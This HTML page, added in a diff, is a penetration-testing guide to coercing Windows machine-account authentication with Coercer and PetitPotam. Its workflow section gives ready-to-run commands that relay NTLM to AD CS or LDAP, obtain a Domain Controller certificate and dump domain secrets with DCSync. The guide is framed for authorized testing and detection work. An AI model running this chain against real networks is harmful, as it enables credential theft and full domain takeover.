@@ -1,0 +1,231 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Coercing Authentication with Coercer and PetitPotam | risks.dev</title>
+<meta name="description" content="Trigger machine account authentication with PetitPotam (MS-EFSR) and Coercer (MS-RPRN, MS-DFSNM, MS-FSRVP, MS-EVEN) via Coercer's scan/coerce/fuzz...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/coercing-authentication-with-coercer-petitpotam">
+<meta property="og:title" content="Coercing Authentication with Coercer and PetitPotam | risks.dev">
+<meta property="og:description" content="Trigger machine account authentication with PetitPotam (MS-EFSR) and Coercer (MS-RPRN, MS-DFSNM, MS-FSRVP, MS-EVEN) via Coercer's scan/coerce/fuzz...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/coercing-authentication-with-coercer-petitpotam">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Coercing Authentication with Coercer and PetitPotam</h1>
+<p class="lead">Trigger machine account authentication with PetitPotam (MS-EFSR) and Coercer (MS-RPRN, MS-DFSNM, MS-FSRVP, MS-EVEN) via Coercer's scan/coerce/fuzz modes, feeding the coerced NTLM auth into a relay against AD CS Web Enrollment (ESC8), LDAP (RBCD), or SMB. Use in authorized engagements to complete a coercion-relay chain against a Domain Controller, or to validate coercion detections and signing/EPA mitigations.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-coercion-method-reference">Coercion Method Reference</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Authentication coercion combined with NTLM relay can yield domain compromise. Use only against systems you own or have explicit written authorization to test. Unauthorized use is illegal.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Many Windows RPC interfaces expose methods that take a UNC path and cause the receiving server to authenticate to that path using its <strong>machine account</strong>. An attacker who can reach these interfaces can force a target (commonly a Domain Controller) to authenticate to an attacker-controlled host. On its own this is &quot;Forced Authentication&quot;; combined with an <strong>NTLM relay</strong>, the coerced machine credential is relayed to a service that does not enforce signing/EPA, most famously AD CS Web Enrollment (<strong>ESC8</strong>), yielding a certificate for the Domain Controller and ultimately domain compromise.</p>
+<p><strong>PetitPotam</strong> (Gilles Lionel / topotam) abuses the MS-EFSR (Encrypting File System Remote Protocol) <code>EfsRpcOpenFileRaw</code> / <code>EfsRpcEncryptFileSrv</code> methods. <strong>Coercer</strong> (p0dalirius) generalizes the technique: it is a Python tool that automatically coerces a Windows server to authenticate to an arbitrary machine through 12 methods spanning multiple protocols — MS-EFSR (PetitPotam), MS-RPRN (PrinterBug/SpoolSample), MS-DFSNM (DFSCoerce), MS-FSRVP (ShadowCoerce), MS-EVEN, and more. Coercer operates in three modes: <strong>scan</strong> (probe which RPC methods are reachable/coercible), <strong>coerce</strong> (trigger authentication), and <strong>fuzz</strong> (research path variations). Sources: <a href="https://github.com/p0dalirius/Coercer" rel="nofollow noopener">p0dalirius/Coercer</a>, <a href="https://github.com/topotam/PetitPotam" rel="nofollow noopener">topotam/PetitPotam</a>, <a href="https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications" rel="nofollow noopener">The Hacker Recipes — Forced Authentications</a>.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>To complete an ESC8/ESC11 chain by forcing a DC to authenticate to a relay</li>
+<li>To trigger machine authentication for NTLM relay to LDAP (RBCD) or SMB</li>
+<li>When a relay target is identified but no inbound authentication is occurring naturally</li>
+<li>During detection engineering to generate coercion telemetry for blue-team tuning</li>
+<li>To validate that DCs/servers are patched and that relay mitigations (signing/EPA) hold</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Authorized scope including coercion and NTLM relay techniques</li>
+<li>Valid (often low-privileged) domain credentials; some methods work unauthenticated against unpatched hosts</li>
+<li>A relay listener (Certipy <code>relay</code> or Impacket <code>ntlmrelayx</code>) on a reachable host</li>
+<li>Network reachability to the target&#39;s RPC endpoints (135 + dynamic, 445)</li>
+<li>Linux attack host with Python 3.8+; install the tools:<pre tabindex="0"><code># Coercer
+pipx install coercer        # or: sudo python3 -m pip install coercer
+coercer --help
+# PetitPotam (source)
+git clone https://github.com/topotam/PetitPotam
+# Impacket (provides ntlmrelayx, dFSCoerce etc.)
+pipx install impacket</code></pre>
+</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Identify which RPC coercion methods a target exposes (scan mode)</li>
+<li>Stand up an NTLM relay pointed at a vulnerable service (e.g., AD CS web enrollment)</li>
+<li>Coerce the target machine account to authenticate to the relay</li>
+<li>Obtain a relayed artifact (DC certificate via ESC8, RBCD write via LDAP)</li>
+<li>Document coercible methods and recommend patching/mitigations</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+<th>Application in this skill</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1187</td>
+<td>Forced Authentication</td>
+<td>Using MS-EFSR/MS-RPRN/MS-DFSNM/MS-FSRVP RPC methods to force a target machine account to authenticate to an attacker-controlled host</td>
+</tr>
+</tbody></table></div>
+<p>Chained techniques: T1557.001 (LLMNR/NBT-NS Poisoning and SMB/NTLM Relay) and T1649 (Steal or Forge Authentication Certificates) when relayed into AD CS.</p>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-scan-the-target-for-coercible-methods">Step 1: Scan the target for coercible methods</h3>
+<p>Use Coercer&#39;s scan mode to enumerate which RPC methods on the target can be leveraged. This identifies the best coercion vector without firing a full attack.</p>
+<pre tabindex="0"><code>coercer scan -u 'attacker' -p 'Passw0rd!' -d corp.local \
+    -t 10.0.0.10 -l 10.0.0.50</code></pre>
+<p><code>-t</code> is the target (e.g., the DC), <code>-l</code> is the listener IP that should receive the coerced authentication.</p>
+<h3 id="s-step-2-stand-up-the-relay-esc8-example">Step 2: Stand up the relay (ESC8 example)</h3>
+<p>In a separate terminal, start the relay aimed at AD CS web enrollment so any relayed DC authentication yields a DomainController certificate.</p>
+<pre tabindex="0"><code># Certipy relay into HTTP web enrollment (ESC8)
+certipy relay -target 'http://CA.CORP.LOCAL' -template 'DomainController'
+
+# Alternative: Impacket ntlmrelayx
+impacket-ntlmrelayx -t http://CA.CORP.LOCAL/certsrv/certfnsh.asp \
+    -smb2support --adcs --template DomainController</code></pre>
+<h3 id="s-step-3-coerce-authentication-with-coercer">Step 3: Coerce authentication with Coercer</h3>
+<p>Trigger the target machine account to authenticate to the relay/listener. <code>--always-continue</code> tries every method until one succeeds.</p>
+<pre tabindex="0"><code>coercer coerce -u 'attacker' -p 'Passw0rd!' -d corp.local \
+    -t 10.0.0.10 -l 10.0.0.50 --always-continue</code></pre>
+<p>To use a single specific method (quieter), filter by method name:</p>
+<pre tabindex="0"><code>coercer coerce -u 'attacker' -p 'Passw0rd!' -d corp.local \
+    -t 10.0.0.10 -l 10.0.0.50 --filter-method-name PetitPotam</code></pre>
+<h3 id="s-step-4-coerce-with-petitpotam-directly-ms-efsr">Step 4: Coerce with PetitPotam directly (MS-EFSR)</h3>
+<p>PetitPotam is the canonical MS-EFSR coercion and works unauthenticated against unpatched DCs. Syntax: <code>petitpotam.py &lt;listener&gt; &lt;target&gt;</code>.</p>
+<pre tabindex="0"><code># Unauthenticated attempt
+python3 PetitPotam.py 10.0.0.50 10.0.0.10
+# Authenticated (more reliable on patched-but-vulnerable hosts)
+python3 PetitPotam.py -u attacker -p 'Passw0rd!' -d corp.local 10.0.0.50 10.0.0.10</code></pre>
+<h3 id="s-step-5-use-the-relayed-result">Step 5: Use the relayed result</h3>
+<p>For ESC8, the relay writes a DC certificate (<code>dc.pfx</code>). Authenticate as the DC and DCSync.</p>
+<pre tabindex="0"><code>certipy auth -pfx 'dc$.pfx' -dc-ip 10.0.0.100
+# Then DCSync with the recovered DC credential
+impacket-secretsdump -k -no-pass 'corp.local/dc$@dc.corp.local' -just-dc</code></pre>
+<h3 id="s-step-6-relay-to-ldap-for-rbcd-alternative-chain">Step 6: Relay to LDAP for RBCD (alternative chain)</h3>
+<p>If ESC8 is unavailable, relay coerced auth to LDAP to configure Resource-Based Constrained Delegation.</p>
+<pre tabindex="0"><code># Relay to LDAP and delegate to attacker-controlled computer account
+impacket-ntlmrelayx -t ldap://dc.corp.local --delegate-access \
+    --escalate-user 'attacker$' -smb2support
+# Then coerce as in Step 3</code></pre>
+<h3 id="s-step-7-fuzz-mode-for-unpatched-path-discovery-research">Step 7: Fuzz mode for unpatched-path discovery (research)</h3>
+<p>Fuzz mode varies UNC paths to find coercion paths bypassing partial patches.</p>
+<pre tabindex="0"><code>coercer fuzz -u 'attacker' -p 'Passw0rd!' -d corp.local \
+    -t 10.0.0.10 -l 10.0.0.50</code></pre>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Resource</th>
+<th>Purpose</th>
+<th>Link</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Coercer</td>
+<td>Multi-method automated coercion (12 methods)</td>
+<td><a href="https://github.com/p0dalirius/Coercer" rel="nofollow noopener">https://github.com/p0dalirius/Coercer</a></td>
+</tr>
+<tr>
+<td>PetitPotam</td>
+<td>MS-EFSR coercion</td>
+<td><a href="https://github.com/topotam/PetitPotam" rel="nofollow noopener">https://github.com/topotam/PetitPotam</a></td>
+</tr>
+<tr>
+<td>Certipy relay</td>
+<td>ESC8/ESC11 relay target</td>
+<td><a href="https://github.com/ly4k/Certipy" rel="nofollow noopener">https://github.com/ly4k/Certipy</a></td>
+</tr>
+<tr>
+<td>Impacket ntlmrelayx</td>
+<td>Relay to AD CS / LDAP / SMB</td>
+<td><a href="https://github.com/fortra/impacket" rel="nofollow noopener">https://github.com/fortra/impacket</a></td>
+</tr>
+<tr>
+<td>The Hacker Recipes</td>
+<td>Coercion &amp; relay theory</td>
+<td><a href="https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications" rel="nofollow noopener">https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-coercion-method-reference">Coercion Method Reference</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Method</th>
+<th>Protocol</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>PetitPotam</td>
+<td>MS-EFSR</td>
+<td>EfsRpcOpenFileRaw / EfsRpcEncryptFileSrv; classic ESC8 trigger</td>
+</tr>
+<tr>
+<td>PrinterBug / SpoolSample</td>
+<td>MS-RPRN</td>
+<td>RpcRemoteFindFirstPrinterChangeNotificationEx; needs Spooler</td>
+</tr>
+<tr>
+<td>DFSCoerce</td>
+<td>MS-DFSNM</td>
+<td>NetrDfsAddStdRoot; often works post-PetitPotam patch</td>
+</tr>
+<tr>
+<td>ShadowCoerce</td>
+<td>MS-FSRVP</td>
+<td>IsPathSupported / IsPathShadowCopied</td>
+</tr>
+<tr>
+<td>Others (Coercer)</td>
+<td>MS-EVEN, etc.</td>
+<td>12 methods total; use <code>scan</code> to enumerate</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Coercer scan identified at least one reachable coercion method on the target</li>
+<li><input disabled="" type="checkbox"> Relay listener stood up against a confirmed vulnerable service</li>
+<li><input disabled="" type="checkbox"> Target machine account successfully coerced to authenticate to the listener</li>
+<li><input disabled="" type="checkbox"> Relayed artifact obtained (DC certificate, RBCD write, or SMB exec)</li>
+<li><input disabled="" type="checkbox"> (ESC8) DC certificate used to authenticate and DCSync demonstrated</li>
+<li><input disabled="" type="checkbox"> Coercible methods documented with affected host and patch recommendation</li>
+<li><input disabled="" type="checkbox"> Relay mitigations (SMB/LDAP signing, EPA, RPC filters) validated or flagged</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>coercing-authentication-with-coercer-petitpotam</code></li>
+<li>MITRE ATT&amp;CK: T1187</li>
+<li>NIST CSF: DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-coercer">Coercer</a>, <a href="/wiki/security-tools#t-petitpotam">PetitPotam</a>, <a href="/wiki/security-tools#t-certipy-relay">Certipy relay</a>, <a href="/wiki/security-tools#t-impacket-ntlmrelayx">Impacket ntlmrelayx</a>, <a href="/wiki/security-tools#t-the-hacker-recipes">The Hacker Recipes</a></li>
+<li><a href="/skills/coercing-authentication-with-coercer-petitpotam/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-ntlm-relay-with-event-correlation">Detecting NTLM Relay with Event Correlation</a></li><li><a href="/wiki/guides/relaying-ntlm-for-adcs-esc8">Relaying NTLM for ADCS ESC8</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-adcs-with-certipy">Exploiting AD CS with Certipy</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/hunting-for-ntlm-relay-attacks">Hunting for NTLM Relay Attacks</a></li><li><a href="/wiki/guides/abusing-dpapi-for-credential-access">Abusing DPAPI for Credential Access</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
